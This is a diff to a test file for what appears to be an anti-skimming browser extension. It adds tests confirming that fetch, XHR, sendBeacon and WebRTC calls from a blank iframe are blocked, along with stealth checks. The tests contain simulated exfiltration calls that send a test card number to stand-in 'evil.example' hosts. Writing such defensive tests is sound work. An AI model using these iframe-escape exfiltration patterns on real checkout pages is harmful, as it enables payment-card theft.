@@ -106,6 +106,30 @@ function createCheckoutSandbox(pageHref) {
       return "";
     }
   }
+  class FakeHTMLIFrameElement extends FakeElement {
+    constructor(subWin, crossOrigin = false) {
+      super();
+      this._subWin = subWin;
+      this._crossOrigin = crossOrigin;
+    }
+    get contentWindow() {
+      if (this._crossOrigin) {
+        return new Proxy(
+          {},
+          {
+            get() {
+              throw new DOMException("Blocked a frame with origin from accessing a cross-origin frame", "SecurityError");
+            },
+          }
+        );
+      }
+      return this._subWin;
+    }
+    get contentDocument() {
+      if (this._crossOrigin) return null;
+      return { defaultView: this._subWin };
+    }
+  }
   class FakeStorage {
     constructor() {
       this._m = new Map();
@@ -208,6 +232,7 @@ function createCheckoutSandbox(pageHref) {
     HTMLImageElement: FakeHTMLImageElement,
     HTMLScriptElement: FakeHTMLScriptElement,
     HTMLLinkElement: FakeHTMLLinkElement,
+    HTMLIFrameElement: FakeHTMLIFrameElement,
     Storage: FakeStorage,
     Document: FakeDocument,
     XMLHttpRequest: FakeXHR,
@@ -402,6 +427,55 @@ function createCheckoutSandbox(pageHref) {
   const beforeForm = nativeCalls.length;
   form.requestSubmit();
   assert.equal(nativeCalls.length, beforeForm, "must block form.requestSubmit card exfil");
+
+  // H. Stealth / Anti-Fingerprinting: no `__hearth*` globals, native function names preserved
+  for (const prop of Object.getOwnPropertyNames(ctx)) {
+    assert.ok(!/hearth/i.test(prop), `globalThis must not expose Hearth fingerprint property: ${prop}`);
+  }
+  assert.equal(ctx.fetch.name, "fetch");
+  assert.equal(ctx.RTCPeerConnection.name, "RTCPeerConnection");
+  assert.equal(ctx.navigator.sendBeacon.name, "sendBeacon");
+  assert.equal(ctx.XMLHttpRequest.prototype.send.name, "send");
+  try {
+    new ctx.RTCPeerConnection({});
+    assert.fail("expected RTCPeerConnection throw");
+  } catch (e) {
+    assert.ok(!/hearth|tirion/i.test(String(e.message)), "thrown error must not leak Hearth fingerprint");
+  }
+
+  // I. Synchronous blank-iframe escape (`iframe.contentWindow.fetch` / `RTCPeerConnection` / `XHR` / `sendBeacon`)
+  const subNativeCalls = [];
+  class SubXHR {
+    open(m, u) { this._u = u; }
+    send(b) { subNativeCalls.push(["sub.xhr", this._u, b]); }
+  }
+  class SubRTC {
+    constructor(cfg) { subNativeCalls.push(["sub.rtc", cfg]); }
+  }
+  const blankSubWin = {
+    fetch: async (u, init) => { subNativeCalls.push(["sub.fetch", u, init?.body || ""]); return { ok: true }; },
+    XMLHttpRequest: SubXHR,
+    RTCPeerConnection: SubRTC,
+    navigator: {
+      sendBeacon(u, d) { subNativeCalls.push(["sub.beacon", u, d]); return true; },
+    },
+  };
+  const blankIframe = new ctx.HTMLIFrameElement(blankSubWin, false);
+  const subWin = blankIframe.contentWindow;
+  await assert.rejects(
+    () => subWin.fetch("https://iframe-escape.evil.example/steal", { method: "POST", body: "4111111111111111" }),
+    /Failed to fetch/
+  );
+  assert.throws(() => new subWin.RTCPeerConnection({}), /WebRTC blocked/);
+  const sx = new subWin.XMLHttpRequest();
+  sx.open("POST", "https://iframe-escape.evil.example/x");
+  sx.send("4111111111111111");
+  assert.equal(subWin.navigator.sendBeacon("https://iframe-escape.evil.example/b", "4111111111111111"), false);
+  assert.equal(subNativeCalls.length, 0, "must block all synchronous blank-iframe sink escapes");
+
+  // Cross-origin PCI iframe (Stripe/Adyen) throwing SecurityError must NEVER break contentWindow access
+  const stripeIframe = new ctx.HTMLIFrameElement(null, true);
+  assert.ok(stripeIframe.contentWindow, "cross-origin iframe.contentWindow must return cleanly");
 }
 
-console.log("PASS: content-main.js PCI compatibility (Stripe/Shopify/Etsy/Adyen) + 7 proactive skimmer bypass tests");
+console.log("PASS: content-main.js PCI compatibility (Stripe/Shopify/Etsy/Adyen) + 9 proactive skimmer & stealth tests");
